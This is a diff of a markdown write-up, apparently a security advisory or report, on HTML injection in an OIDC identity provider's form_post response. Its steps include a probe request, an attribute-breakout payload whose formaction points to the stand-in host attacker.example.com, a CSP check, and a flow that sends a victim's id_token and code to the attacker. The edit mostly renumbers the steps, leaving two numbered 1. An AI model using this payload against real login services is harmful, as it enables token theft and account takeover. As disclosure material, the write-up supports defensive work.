@@ -14,25 +14,30 @@ OIDC `response_mode=form_post` → HTML w/ form auto-submitting tokens to relyin
 ## Exploitation Methodology
 
 1. **Confirm reflection:**
+
    ```
    GET /authorize?client_id=<id>&response_type=code&response_mode=form_post
      &redirect_uri=https://target.example.com/callback
      &scope=openid&state=PROBE123&nonce=test
    ```
+
  `value="PROBE123"` → direct reflection confirmed.
 
-2. **Break out of value attr:**
+1. **Break out of value attr:**
+
    ```
    "><input type=submit value=Click! formaction=//attacker.example.com>
    ```
 
-3. **Verify CSP:**
+2. **Verify CSP:**
+
    ```bash
    curl -sI "https://id.target.example.com/authorize?..." | grep -i content-security-policy
    # Confirm script-src locked down but form-action absent
    ```
 
 3. **Craft authorization URL:**
+
    ```
    https://id.target.example.com/login
      ?client_id=<app_client_id>
@@ -44,11 +49,11 @@ OIDC `response_mode=form_post` → HTML w/ form auto-submitting tokens to relyin
      &response_mode=form_post
    ```
 
-5. Victim authenticates → IdP issues form_post HTML w/ injected button alongside token fields.
+4. Victim authenticates → IdP issues form_post HTML w/ injected button alongside token fields.
 
-6. Victim clicks injected button → browser POSTs form (incl `id_token`, `code`, `state`) to attacker.
+5. Victim clicks injected button → browser POSTs form (incl `id_token`, `code`, `state`) to attacker.
 
-7. Attacker receives token → authenticates to RP as victim.
+6. Attacker receives token → authenticates to RP as victim.
 
 ## Example Requests and Responses
 
